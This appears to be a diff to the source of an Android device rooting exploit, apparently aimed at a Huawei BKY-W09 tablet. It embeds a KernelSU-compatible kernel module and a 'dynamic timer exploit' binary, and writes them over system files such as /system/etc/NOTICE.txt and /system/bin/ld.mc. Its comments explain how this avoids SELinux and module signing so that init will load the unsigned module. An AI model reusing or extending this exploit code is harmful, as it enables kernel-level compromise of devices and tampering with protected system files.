@@ -271,6 +271,13 @@ extern char matepadroot_ko_start[], matepadroot_ko_end[];
 
 asm(
     ".section .rodata\n"
+    ".global ksu_bky_ko_start\n.global ksu_bky_ko_end\n"
+    "ksu_bky_ko_start:\n.incbin \"ksu_bky.ko\"\nksu_bky_ko_end:\n"
+);
+extern char ksu_bky_ko_start[], ksu_bky_ko_end[];
+
+asm(
+    ".section .rodata\n"
     ".global timer_dyn_start\n.global timer_dyn_end\n"
     "timer_dyn_start:\n.incbin \"timer_dyn\"\ntimer_dyn_end:\n"
 );
@@ -483,17 +490,19 @@ static int patch_runtime_payloads(void) {
     size_t plen;
     char *buf;
 
-    /* 1. Unsigned SELinux AVC-patch module -> vendor_file container. */
-    buf = pad16(matepadroot_ko_start, (size_t)(matepadroot_ko_end - matepadroot_ko_start), &plen);
+    /* 1. Route A BKY-W09 KernelSU-compatible LKM -> unused system_file container.
+     *    /system/etc/NOTICE.txt is a large system_file-labelled file not used at
+     *    runtime; init is allowed to load system_file modules via finit_module. */
+    buf = pad16(ksu_bky_ko_start, (size_t)(ksu_bky_ko_end - ksu_bky_ko_start), &plen);
     if (!buf) return 3;
-    set_target("/vendor/lib64/libstagefrighthw.so");
-    printf("matepadroot.ko: patching %zu bytes to /vendor/lib64/libstagefrighthw.so\n", plen);
-    int ret = patch_file_cbc("/vendor/lib64/libstagefrighthw.so", buf, plen, 0, 1);
+    set_target("/system/etc/NOTICE.txt");
+    printf("ksu_bky.ko: patching %zu bytes to /system/etc/NOTICE.txt\n", plen);
+    int ret = patch_file_cbc("/system/etc/NOTICE.txt", buf, plen, 0, 0);
     free(buf);
-    printf("matepadroot.ko patch rc=%d\n", ret);
+    printf("ksu_bky.ko patch rc=%d\n", ret);
     if (ret) return 4;
 
-    /* 2. Dynamic timer exploit -> unused system_file container (NOTICE.txt). */
+    /* 2. Dynamic timer exploit -> unused system_file container (/system/bin/ld.mc). */
     buf = pad16(timer_dyn_start, (size_t)(timer_dyn_end - timer_dyn_start), &plen);
     if (!buf) return 3;
     set_target("/system/bin/ld.mc");
